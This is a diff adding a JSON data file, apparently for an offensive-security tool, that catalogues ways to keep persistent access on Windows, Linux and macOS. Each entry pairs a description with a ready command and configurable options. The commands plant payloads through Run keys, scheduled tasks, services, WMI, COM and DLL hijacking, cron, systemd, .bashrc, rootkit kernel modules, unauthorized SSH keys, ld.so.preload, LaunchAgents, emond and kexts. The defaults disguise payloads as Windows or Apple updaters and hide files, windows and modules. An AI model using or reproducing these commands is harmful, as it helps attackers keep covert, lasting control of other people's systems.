@@ -1,0 +1,344 @@
+{
+    "persistenceMethods": {
+      "windows": [
+        {
+          "id": "registry-run",
+          "name": "Registry Run Keys",
+          "description": "Add registry entries to execute payload at system startup",
+          "privileges": "User",
+          "risk": "Medium",
+          "details": "Registry Run keys are a common persistence mechanism that allows programs to start automatically when a user logs in. These keys are located in the Windows Registry and can be modified to include malicious payloads.",
+          "implementation": "REG ADD \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /V \"WindowsUpdate\" /t REG_SZ /F /D \"C:\\Windows\\Temp\\svchost.exe\"",
+          "configOptions": [
+            { 
+              "name": "Registry Key", 
+              "type": "select", 
+              "options": [
+                "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", 
+                "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", 
+                "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce"
+              ] 
+            },
+            { "name": "Key Name", "type": "text", "default": "WindowsUpdate" },
+            { "name": "Payload Path", "type": "text", "default": "C:\\Windows\\Temp\\svchost.exe" },
+            { "name": "Command Arguments", "type": "text", "default": "" },
+            { "name": "Hide Window", "type": "checkbox", "default": true },
+            { "name": "Create Backup Copy", "type": "checkbox", "default": false }
+          ]
+        },
+        {
+          "id": "scheduled-tasks",
+          "name": "Scheduled Tasks",
+          "description": "Create scheduled tasks to execute payload at specific times",
+          "privileges": "User",
+          "risk": "Medium",
+          "details": "Windows Task Scheduler allows for the creation of tasks that can run automatically at specified times or events. This can be used to establish persistence by scheduling a malicious payload to run at regular intervals or system events.",
+          "implementation": "schtasks /create /tn \"Windows Update Assistant\" /tr \"C:\\Windows\\Temp\\updater.exe\" /sc daily /st 09:00 /ru \"System\"",
+          "configOptions": [
+            { "name": "Task Name", "type": "text", "default": "Windows Update Assistant" },
+            { "name": "Payload Path", "type": "text", "default": "C:\\Windows\\Temp\\updater.exe" },
+            { "name": "Schedule Type", "type": "select", "options": ["daily", "weekly", "monthly", "onstart", "onlogon"] },
+            { "name": "Start Time", "type": "text", "default": "09:00" },
+            { "name": "Run As", "type": "select", "options": ["System", "Current User"] },
+            { "name": "Hidden Task", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "windows-services",
+          "name": "Windows Services",
+          "description": "Create or modify Windows services to maintain persistence",
+          "privileges": "Admin",
+          "risk": "High",
+          "details": "Windows services run in the background and can start automatically when the system boots, making them ideal for persistence. Creating or modifying services requires administrative privileges but provides a robust persistence mechanism.",
+          "implementation": "sc create \"Windows Update Service\" binPath= \"C:\\Windows\\Temp\\service.exe\" start= auto",
+          "configOptions": [
+            { "name": "Service Name", "type": "text", "default": "Windows Update Service" },
+            { "name": "Display Name", "type": "text", "default": "Windows Update Background Service" },
+            { "name": "Binary Path", "type": "text", "default": "C:\\Windows\\Temp\\service.exe" },
+            { "name": "Start Type", "type": "select", "options": ["auto", "demand", "delayed-auto"] },
+            { "name": "Service Description", "type": "text", "default": "Provides system update functionality" },
+            { "name": "Recovery Options", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "wmi-event",
+          "name": "WMI Event Subscription",
+          "description": "Use WMI events to trigger payload execution",
+          "privileges": "Admin",
+          "risk": "High",
+          "details": "Windows Management Instrumentation (WMI) event subscriptions can be used to execute code when specific system events occur. This technique is stealthy as it doesn't create traditional persistence artifacts.",
+          "implementation": "wmic /namespace:\"\\\\root\\subscription\" path __EventFilter create Name=\"UpdateFilter\", EventNameSpace=\"root\\cimv2\", QueryLanguage=\"WQL\", Query=\"SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'\"",
+          "configOptions": [
+            { "name": "Event Filter Name", "type": "text", "default": "UpdateFilter" },
+            { "name": "Event Query", "type": "text", "default": "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'" },
+            { "name": "Consumer Type", "type": "select", "options": ["CommandLineEventConsumer", "ActiveScriptEventConsumer"] },
+            { "name": "Consumer Name", "type": "text", "default": "UpdateConsumer" },
+            { "name": "Command Line", "type": "text", "default": "C:\\Windows\\Temp\\wmiexec.exe" },
+            { "name": "Run Interactively", "type": "checkbox", "default": false }
+          ]
+        },
+        {
+          "id": "startup-folder",
+          "name": "Startup Folder",
+          "description": "Place payload in user or system startup folder",
+          "privileges": "User",
+          "risk": "Low",
+          "details": "Windows has dedicated startup folders for both the current user and all users. Any executable placed in these folders will run automatically when a user logs in, providing a simple persistence mechanism.",
+          "implementation": "copy payload.exe \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\updater.exe\"",
+          "configOptions": [
+            { "name": "Startup Location", "type": "select", "options": ["Current User", "All Users"] },
+            { "name": "Payload Name", "type": "text", "default": "updater.exe" },
+            { "name": "Payload Path", "type": "text", "default": "C:\\Windows\\Temp\\payload.exe" },
+            { "name": "Create Shortcut", "type": "checkbox", "default": false },
+            { "name": "Hide File Attributes", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "com-hijacking",
+          "name": "COM Hijacking",
+          "description": "Modify COM object registration to execute payload",
+          "privileges": "Admin",
+          "risk": "High",
+          "details": "Component Object Model (COM) hijacking involves modifying registry entries for COM objects to point to a malicious executable. When applications request the COM object, the malicious code is executed instead.",
+          "implementation": "REG ADD \"HKCU\\Software\\Classes\\CLSID\\{00000000-0000-0000-0000-000000000000}\\InprocServer32\" /ve /t REG_SZ /d \"C:\\Windows\\Temp\\comhijack.dll\" /f",
+          "configOptions": [
+            { "name": "COM CLSID", "type": "text", "default": "{00000000-0000-0000-0000-000000000000}" },
+            { "name": "DLL Path", "type": "text", "default": "C:\\Windows\\Temp\\comhijack.dll" },
+            { "name": "Registry Hive", "type": "select", "options": ["HKCU", "HKLM"] },
+            { "name": "ThreadingModel", "type": "select", "options": ["Apartment", "Both", "Free", "Neutral"] },
+            { "name": "Backup Original", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "dll-search-order",
+          "name": "DLL Search Order Hijacking",
+          "description": "Place malicious DLL in search path for legitimate applications",
+          "privileges": "User/Admin",
+          "risk": "Medium",
+          "details": "DLL search order hijacking exploits the way Windows searches for DLLs when an application loads. By placing a malicious DLL with the same name as a legitimate DLL in a location that is searched earlier, the malicious code will be executed.",
+          "implementation": "copy malicious.dll C:\\Program Files\\Application\\needed.dll",
+          "configOptions": [
+            { "name": "Target Application", "type": "text", "default": "C:\\Program Files\\Application\\app.exe" },
+            { "name": "DLL Name", "type": "text", "default": "needed.dll" },
+            { "name": "Malicious DLL Path", "type": "text", "default": "C:\\Windows\\Temp\\malicious.dll" },
+            { "name": "Proxy Original Functions", "type": "checkbox", "default": true },
+            { "name": "Export Table Matching", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "registry-autorun",
+          "name": "Registry Autorun",
+          "description": "Modify autorun registry entries for common applications",
+          "privileges": "User",
+          "risk": "Medium",
+          "details": "Many applications have registry keys that control what runs when they start. By modifying these keys, malicious code can be executed whenever the application is launched.",
+          "implementation": "REG ADD \"HKCU\\Software\\Microsoft\\Office\\16.0\\Word\\Security\\Trusted Documents\\TrustedLocations\" /v \"Location1\" /t REG_SZ /d \"C:\\Windows\\Temp\\macros\\\" /f",
+          "configOptions": [
+            { "name": "Target Application", "type": "select", "options": ["Microsoft Office", "Internet Explorer", "Firefox", "Chrome"] },
+            { "name": "Registry Key", "type": "text", "default": "HKCU\\Software\\Microsoft\\Office\\16.0\\Word\\Security" },
+            { "name": "Value Name", "type": "text", "default": "AccessVBOM" },
+            { "name": "Value Data", "type": "text", "default": "1" },
+            { "name": "Value Type", "type": "select", "options": ["REG_SZ", "REG_DWORD", "REG_BINARY"] }
+          ]
+        }
+      ],
+      "linux": [
+        {
+          "id": "cron-jobs",
+          "name": "Cron Jobs",
+          "description": "Schedule tasks to run at specified intervals",
+          "privileges": "User",
+          "risk": "Medium",
+          "details": "Cron is a time-based job scheduler in Unix-like operating systems. It allows tasks to be automatically run at specified times or intervals, making it an ideal persistence mechanism.",
+          "implementation": "echo \"*/10 * * * * /tmp/updater.sh\" | crontab -",
+          "configOptions": [
+            { "name": "Schedule", "type": "text", "default": "*/10 * * * *" },
+            { "name": "Command", "type": "text", "default": "/tmp/updater.sh" },
+            { "name": "User Crontab", "type": "select", "options": ["Current User", "root", "www-data"] },
+            { "name": "Log Output", "type": "checkbox", "default": false },
+            { "name": "Hide Process", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "init-scripts",
+          "name": "Init Scripts",
+          "description": "Add startup scripts to init system (SysV, systemd, etc.)",
+          "privileges": "Root",
+          "risk": "High",
+          "details": "Init systems like SysV init, systemd, or Upstart control how services are started, stopped, and managed on Linux systems. Adding malicious services to these systems ensures they start automatically on boot.",
+          "implementation": "cat > /etc/systemd/system/update-service.service << EOF\n[Unit]\nDescription=System Update Service\n\n[Service]\nExecStart=/tmp/update-service.sh\nRestart=always\n\n[Install]\nWantedBy=multi-user.target\nEOF\nsystemctl enable update-service",
+          "configOptions": [
+            { "name": "Init System", "type": "select", "options": ["systemd", "SysV init", "Upstart"] },
+            { "name": "Service Name", "type": "text", "default": "update-service" },
+            { "name": "Service Description", "type": "text", "default": "System Update Service" },
+            { "name": "ExecStart", "type": "text", "default": "/tmp/update-service.sh" },
+            { "name": "User", "type": "text", "default": "root" },
+            { "name": "Restart Policy", "type": "select", "options": ["always", "on-failure", "no"] }
+          ]
+        },
+        {
+          "id": "bash-profile",
+          "name": "Bash Profile",
+          "description": "Modify shell profile files to execute commands at login",
+          "privileges": "User",
+          "risk": "Low",
+          "details": "Shell profile files like .bashrc, .bash_profile, or .profile are executed when a user logs in or opens a new shell. Adding malicious commands to these files ensures they run whenever a user starts a session.",
+          "implementation": "echo \"nohup /tmp/backdoor &>/dev/null &\" >> ~/.bashrc",
+          "configOptions": [
+            { "name": "Profile File", "type": "select", "options": [".bashrc", ".bash_profile", ".profile", ".zshrc"] },
+            { "name": "Command", "type": "text", "default": "nohup /tmp/backdoor &>/dev/null &" },
+            { "name": "User", "type": "select", "options": ["Current User", "All Users"] },
+            { "name": "Hide Output", "type": "checkbox", "default": true },
+            { "name": "Background Process", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "kernel-modules",
+          "name": "Kernel Modules",
+          "description": "Load malicious kernel modules for persistent access",
+          "privileges": "Root",
+          "risk": "Very High",
+          "details": "Kernel modules can be loaded to extend the functionality of the Linux kernel. Malicious kernel modules can provide persistent access at the highest privilege level, but they require root access to install and are highly detectable.",
+          "implementation": "insmod /tmp/rootkit.ko\necho \"rootkit\" >> /etc/modules",
+          "configOptions": [
+            { "name": "Module Path", "type": "text", "default": "/tmp/rootkit.ko" },
+            { "name": "Module Name", "type": "text", "default": "system_update" },
+            { "name": "Load at Boot", "type": "checkbox", "default": true },
+            { "name": "Hide Module", "type": "checkbox", "default": true },
+            { "name": "Kernel Version", "type": "text", "default": "5.4.0" }
+          ]
+        },
+        {
+          "id": "ssh-keys",
+          "name": "SSH Keys",
+          "description": "Add SSH keys for persistent remote access",
+          "privileges": "User",
+          "risk": "Medium",
+          "details": "Adding unauthorized SSH keys to a user's authorized_keys file allows for persistent remote access to the system without requiring a password.",
+          "implementation": "mkdir -p ~/.ssh\necho \"ssh-rsa AAAAB3NzaC1yc2EAAA...\" >> ~/.ssh/authorized_keys\nchmod 600 ~/.ssh/authorized_keys",
+          "configOptions": [
+            { "name": "SSH Key", "type": "text", "default": "ssh-rsa AAAAB3NzaC1yc2EAAA..." },
+            { "name": "User", "type": "select", "options": ["Current User", "root"] },
+            { "name": "Backup Original", "type": "checkbox", "default": true },
+            { "name": "Set Permissions", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "ld-preload",
+          "name": "LD_PRELOAD",
+          "description": "Use LD_PRELOAD to inject malicious code into processes",
+          "privileges": "User/Root",
+          "risk": "High",
+          "details": "LD_PRELOAD is an environment variable that can be used to load a shared library before all others, allowing function hooking and code injection into processes.",
+          "implementation": "echo \"/tmp/hook.so\" > /etc/ld.so.preload",
+          "configOptions": [
+            { "name": "Shared Library Path", "type": "text", "default": "/tmp/hook.so" },
+            { "name": "Target Process", "type": "text", "default": "All Processes" },
+            { "name": "Preload Method", "type": "select", "options": ["Global (/etc/ld.so.preload)", "Environment Variable"] },
+            { "name": "Function Hook", "type": "text", "default": "connect" },
+            { "name": "Hide Library", "type": "checkbox", "default": true }
+          ]
+        }
+      ],
+      "macos": [
+        {
+          "id": "launch-agents",
+          "name": "Launch Agents/Daemons",
+          "description": "Create LaunchAgents or LaunchDaemons for persistence",
+          "privileges": "User/Admin",
+          "risk": "Medium",
+          "details": "macOS uses Launch Agents and Launch Daemons to automatically start processes at boot or login. These are defined in property list (plist) files and can be installed at the user or system level.",
+          "implementation": "cat > ~/Library/LaunchAgents/com.apple.updater.plist << EOF\n<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n<plist version=\"1.0\">\n<dict>\n\t<key>Label</key>\n\t<string>com.apple.updater</string>\n\t<key>ProgramArguments</key>\n\t<array>\n\t\t<string>/tmp/updater.sh</string>\n\t</array>\n\t<key>RunAtLoad</key>\n\t<true/>\n</dict>\n</plist>\nEOF\nlaunchctl load ~/Library/LaunchAgents/com.apple.updater.plist",
+          "configOptions": [
+            { "name": "Type", "type": "select", "options": ["LaunchAgent", "LaunchDaemon"] },
+            { "name": "Label", "type": "text", "default": "com.apple.updater" },
+            { "name": "Program", "type": "text", "default": "/tmp/updater.sh" },
+            { "name": "RunAtLoad", "type": "checkbox", "default": true },
+            { "name": "KeepAlive", "type": "checkbox", "default": false },
+            { "name": "StartInterval", "type": "text", "default": "300" }
+          ]
+        },
+        {
+          "id": "login-items",
+          "name": "Login Items",
+          "description": "Add application to user login items",
+          "privileges": "User",
+          "risk": "Low",
+          "details": "Login Items are applications, documents, or servers that open automatically when a user logs in to their Mac. These can be managed through System Preferences or programmatically.",
+          "implementation": "osascript -e 'tell application \"System Events\" to make login item at end with properties {path:\"/Applications/Updater.app\", hidden:true}'",
+          "configOptions": [
+            { "name": "Application Path", "type": "text", "default": "/Applications/Updater.app" },
+            { "name": "Hidden", "type": "checkbox", "default": true },
+            { "name": "User", "type": "select", "options": ["Current User", "All Users"] }
+          ]
+        },
+        {
+          "id": "startup-scripts",
+          "name": "Startup Scripts",
+          "description": "Create startup or periodic scripts",
+          "privileges": "Admin",
+          "risk": "Medium",
+          "details": "macOS has several locations for startup scripts that run at boot time or periodically. These include /etc/rc.common, /etc/periodic/, and others.",
+          "implementation": "cat > /etc/periodic/daily/update.sh << EOF\n#!/bin/sh\n/tmp/backdoor &\nEOF\nchmod +x /etc/periodic/daily/update.sh",
+          "configOptions": [
+            { "name": "Script Type", "type": "select", "options": ["daily", "weekly", "monthly", "rc.common"] },
+            { "name": "Script Name", "type": "text", "default": "update.sh" },
+            { "name": "Command", "type": "text", "default": "/tmp/backdoor &" },
+            { "name": "Make Executable", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "dylib-hijacking",
+          "name": "Dylib Hijacking",
+          "description": "Exploit dynamic library loading for code execution",
+          "privileges": "User",
+          "risk": "High",
+          "details": "Similar to DLL hijacking on Windows, dylib hijacking exploits the way macOS searches for dynamic libraries. By placing a malicious library in a location that is searched before the legitimate library, code execution can be achieved.",
+          "implementation": "DYLD_INSERT_LIBRARIES=/tmp/malicious.dylib /Applications/Target.app/Contents/MacOS/Target",
+          "configOptions": [
+            { "name": "Target Application", "type": "text", "default": "/Applications/Target.app" },
+            { "name": "Dylib Path", "type": "text", "default": "/tmp/malicious.dylib" },
+            { "name": "Hijack Method", "type": "select", "options": ["DYLD_INSERT_LIBRARIES", "Install Name", "Search Path"] },
+            { "name": "Proxy Original", "type": "checkbox", "default": true }
+          ]
+        },
+        {
+          "id": "kernel-extensions",
+          "name": "Kernel Extensions",
+          "description": "Install kernel extensions for system-level persistence",
+          "privileges": "Admin",
+          "risk": "Very High",
+          "details": "Kernel extensions (kexts) in macOS allow code to run in kernel space. While modern macOS versions have increased security around kexts, they can still be used for persistence with the right privileges.",
+          "implementation": "cp -R /tmp/MyKext.kext /Library/Extensions/\nkextload /Library/Extensions/MyKext.kext",
+          "configOptions": [
+            { "name": "Kext Path", "type": "text", "default": "/tmp/MyKext.kext" },
+            { "name": "Installation Path", "type": "select", "options": ["/Library/Extensions", "/System/Library/Extensions"] },
+            { "name": "Load at Boot", "type": "checkbox", "default": true },
+            { "name": "Sign Kext", "type": "checkbox", "default": true },
+            { "name": "Developer ID", "type": "text", "default": "Apple Development: Developer Name" }
+          ]
+        },
+        {
+          "id": "emond-rules",
+          "name": "Emond Rules",
+          "description": "Create Event Monitor Daemon rules for persistence",
+          "privileges": "Admin",
+          "risk": "Medium",
+          "details": "The Event Monitor Daemon (emond) in macOS can be configured to run commands when specific events occur. This is a lesser-known persistence mechanism that can be effective for maintaining access.",
+          "implementation": "cat > /etc/emond.d/rules/startup.plist << EOF\n<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n<plist version=\"1.0\">\n<array>\n\t<dict>\n\t\t<key>name</key>\n\t\t<string>startup</string>\n\t\t<key>enabled</key>\n\t\t<true/>\n\t\t<key>eventTypes</key>\n\t\t<array>\n\t\t\t<string>startup</string>\n\t\t</array>\n\t\t<key>actions</key>\n\t\t<array>\n\t\t\t<dict>\n\t\t\t\t<key>command</key>\n\t\t\t\t<string>/tmp/backdoor.sh</string>\n\t\t\t</dict>\n\t\t</array>\n\t</dict>\n</array>\n</plist>\nEOF",
+          "configOptions": [
+            { "name": "Rule Name", "type": "text", "default": "startup" },
+            { "name": "Event Type", "type": "select", "options": ["startup", "auth.success", "auth.failure", "fs.mount"] },
+            { "name": "Command", "type": "text", "default": "/tmp/backdoor.sh" },
+            { "name": "Enabled", "type": "checkbox", "default": true }
+          ]
+        }
+      ]
+    },
+    "metadata": {
+      "version": "1.0",
+      "created": "2025-05-03",
+      "author": "SecurityLab",
+      "description": "Comprehensive collection of system persistence methods for Windows, Linux, and macOS operating systems"
+    }
+  }
